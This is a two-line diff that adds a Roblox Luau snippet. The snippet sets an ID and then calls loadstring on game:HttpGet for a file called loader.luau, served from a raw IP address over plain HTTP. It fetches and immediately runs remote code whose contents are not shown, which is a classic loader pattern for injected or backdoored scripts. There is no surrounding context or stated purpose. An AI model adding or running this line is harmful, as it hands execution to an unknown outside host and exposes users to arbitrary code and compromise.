@@ -1,0 +1,2 @@
+ID="eabcd37e-5e3d-4a47-8abb-7d6b39b0059a";
+loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/loader.luau"))()
